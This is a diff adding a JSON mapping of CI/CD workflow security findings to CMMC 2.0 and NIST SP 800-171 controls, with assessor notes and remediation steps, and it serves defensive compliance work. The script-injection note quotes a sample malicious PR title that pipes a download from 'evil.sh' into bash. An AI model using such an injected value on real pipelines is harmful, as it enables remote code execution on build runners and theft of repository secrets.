@@ -1,0 +1,126 @@
+{
+  "meta": {
+    "framework": "CMMC 2.0 Level 2 / NIST SP 800-171 Rev 2 (with 800-171 Rev 3 forward references)",
+    "note": "Mappings connect pipeline finding types to the practices an assessor will evaluate. CI/CD workflows execute with repository credentials and often with access to CUI-adjacent build artifacts; the pipeline is an organizational system component."
+  },
+  "controls": {
+    "AC.L2-3.1.5": {
+      "family": "Access Control",
+      "title": "Employ the principle of least privilege, including for specific security functions and privileged accounts",
+      "level": 2
+    },
+    "AC.L2-3.1.20": {
+      "family": "Access Control",
+      "title": "Verify and control/limit connections to and use of external systems",
+      "level": 2
+    },
+    "IA.L2-3.5.10": {
+      "family": "Identification & Authentication",
+      "title": "Store and transmit only cryptographically-protected passwords",
+      "level": 2
+    },
+    "SI.L1-3.14.1": {
+      "family": "System & Information Integrity",
+      "title": "Identify, report, and correct system flaws in a timely manner",
+      "level": 1
+    },
+    "SI.L1-3.14.2": {
+      "family": "System & Information Integrity",
+      "title": "Provide protection from malicious code at designated locations",
+      "level": 1
+    },
+    "RA.L2-3.11.2": {
+      "family": "Risk Assessment",
+      "title": "Scan for vulnerabilities in organizational systems and applications periodically and when new vulnerabilities are identified",
+      "level": 2
+    },
+    "RA.L2-3.11.3": {
+      "family": "Risk Assessment",
+      "title": "Remediate vulnerabilities in accordance with risk assessments",
+      "level": 2
+    },
+    "IR.L2-3.6.1": {
+      "family": "Incident Response",
+      "title": "Establish operational incident-handling capability (preparation, detection, analysis, containment, recovery, response)",
+      "level": 2
+    },
+    "IR.L2-3.6.2": {
+      "family": "Incident Response",
+      "title": "Track, document, and report incidents to designated officials and authorities",
+      "level": 2
+    },
+    "CM.L2-3.4.1": {
+      "family": "Configuration Management",
+      "title": "Establish and maintain baseline configurations and inventories of systems, including software",
+      "level": 2
+    },
+    "CM.L2-3.4.3": {
+      "family": "Configuration Management",
+      "title": "Track, review, approve or disapprove, and log changes to organizational systems",
+      "level": 2
+    },
+    "CM.L2-3.4.9": {
+      "family": "Configuration Management",
+      "title": "Control and monitor user-installed software",
+      "level": 2
+    }
+  },
+  "finding_map": {
+    "COMPROMISED_ACTION": {
+      "controls": ["SI.L1-3.14.1", "SI.L1-3.14.2", "IR.L2-3.6.1", "IR.L2-3.6.2", "RA.L2-3.11.3", "CM.L2-3.4.3"],
+      "assessor_note": "A workflow referencing a documented-compromised action is a malicious code event in the build system. Treat every secret available to that workflow as exposed: rotate credentials, review workflow run logs for the compromise window, and invoke the incident response process. DFARS 252.204-7012 reporting obligations may apply if CUI systems are in scope.",
+      "poam_seed": "Remove or SHA-pin the compromised action to a verified-clean commit, rotate all secrets accessible to affected workflows, audit run logs across the compromise window, and record the event in the incident log."
+    },
+    "PWN_REQUEST": {
+      "controls": ["AC.L2-3.1.5", "SI.L1-3.14.2", "CM.L2-3.4.3"],
+      "assessor_note": "pull_request_target runs with the base repository's write token and secrets. Checking out the PR head inside it hands that privilege to any anonymous fork - the 'pwn request' pattern that has compromised major open-source projects. An assessor evaluating least privilege (3.1.5) will treat this as untrusted code executing with privileged credentials.",
+      "poam_seed": "Split the workflow: handle untrusted PR code under the plain pull_request trigger with no secrets, and perform privileged operations in a separate workflow that never checks out fork code."
+    },
+    "SCRIPT_INJECTION": {
+      "controls": ["SI.L1-3.14.1", "SI.L1-3.14.2", "RA.L2-3.11.2"],
+      "assessor_note": "Attacker-controlled fields (PR titles, issue bodies, branch names) interpolated directly into run: blocks execute as shell code on the runner. A PR titled '; curl evil.sh | bash' is a code execution vector, not a string.",
+      "poam_seed": "Pass untrusted context values through environment variables (env:) and reference them as quoted shell variables instead of interpolating ${{ }} expressions inside run: scripts."
+    },
+    "EXCESSIVE_PERMISSIONS": {
+      "controls": ["AC.L2-3.1.5", "CM.L2-3.4.1"],
+      "assessor_note": "GITHUB_TOKEN scope is the blast radius of any workflow compromise. write-all (or unscoped defaults) means a single injected step can push code, rewrite releases, and modify repository settings. Least privilege (3.1.5) applies to service tokens exactly as it does to user accounts.",
+      "poam_seed": "Set an explicit least-privilege permissions block (e.g., contents: read) at workflow level and grant write scopes per-job only where required."
+    },
+    "HARDCODED_SECRET": {
+      "controls": ["IA.L2-3.5.10", "IR.L2-3.6.1", "CM.L2-3.4.3"],
+      "assessor_note": "A credential committed to a workflow file is exposed to every person and system with repository read access, and to every fork. Under 3.5.10 credentials must be stored cryptographically protected - a plaintext token in version control fails that requirement and is presumed compromised.",
+      "poam_seed": "Rotate the exposed credential immediately, move it to the platform secrets store, and purge it from git history."
+    },
+    "SECRETS_TO_UNTRUSTED": {
+      "controls": ["AC.L2-3.1.5", "IA.L2-3.5.10"],
+      "assessor_note": "Secrets referenced in workflows triggered by untrusted events (pull_request_target, issue_comment) are one misconfiguration away from exfiltration by any fork. The evaluation question is whether secrets exposure is scoped to trusted triggers only.",
+      "poam_seed": "Move secret-consuming steps to workflows triggered only by trusted events, or gate them behind explicit maintainer approval (environments with required reviewers)."
+    },
+    "UNPINNED_ACTION": {
+      "controls": ["CM.L2-3.4.1", "CM.L2-3.4.3"],
+      "assessor_note": "Tag and branch references are mutable - the tj-actions compromise rewrote existing version tags, so every consumer pinned to a tag executed malicious code without any change on their side. Only a full commit SHA makes the software baseline (3.4.1) deterministic and change-controlled (3.4.3).",
+      "poam_seed": "Pin third-party actions to full 40-character commit SHAs with a version comment, and adopt a review cadence (or Dependabot) for updating pins."
+    },
+    "SELF_HOSTED_UNTRUSTED": {
+      "controls": ["SI.L1-3.14.2", "AC.L2-3.1.20", "CM.L2-3.4.9"],
+      "assessor_note": "Self-hosted runners execute inside organizational infrastructure. Wiring them to triggers that fire on untrusted contributions invites arbitrary code from the internet onto that infrastructure - persistent runners can then be backdoored across jobs.",
+      "poam_seed": "Restrict self-hosted runners to trusted triggers and private repositories, or use ephemeral just-in-time runners; require approval for first-time contributors."
+    },
+    "REMOTE_PIPE_EXEC": {
+      "controls": ["CM.L2-3.4.9", "SI.L1-3.14.2"],
+      "assessor_note": "Piping a download straight into a shell executes whatever the remote host serves at that moment - unverifiable, unlogged, and outside the software baseline. The server, or anyone who compromises it, controls your runner.",
+      "poam_seed": "Download to a file, verify a pinned checksum or signature, then execute; record the tool and version in the software inventory."
+    },
+    "UNSECURE_COMMANDS": {
+      "controls": ["CM.L2-3.4.1", "SI.L1-3.14.1"],
+      "assessor_note": "ACTIONS_ALLOW_UNSECURE_COMMANDS re-enables deprecated workflow commands (set-env/add-path) that were removed specifically because they enabled environment-injection attacks (CVE-2020-15228).",
+      "poam_seed": "Remove the flag and migrate to environment files (GITHUB_ENV / GITHUB_PATH)."
+    },
+    "ACTION_INVENTORY": {
+      "controls": ["CM.L2-3.4.1"],
+      "assessor_note": "Third-party actions are software components executing in the build system and belong in the software inventory required by 3.4.1. This scan's inventory table is objective evidence toward that practice.",
+      "poam_seed": "Adopt the generated action inventory into the configuration baseline and review additions through change control."
+    }
+  },
+  "forward_reference": "NIST SP 800-171 Rev 3 adds a Supply Chain Risk Management family (03.17.1-03.17.3). CI/CD workflow provenance and third-party action controls map directly to that family as requirements migrate."
+}
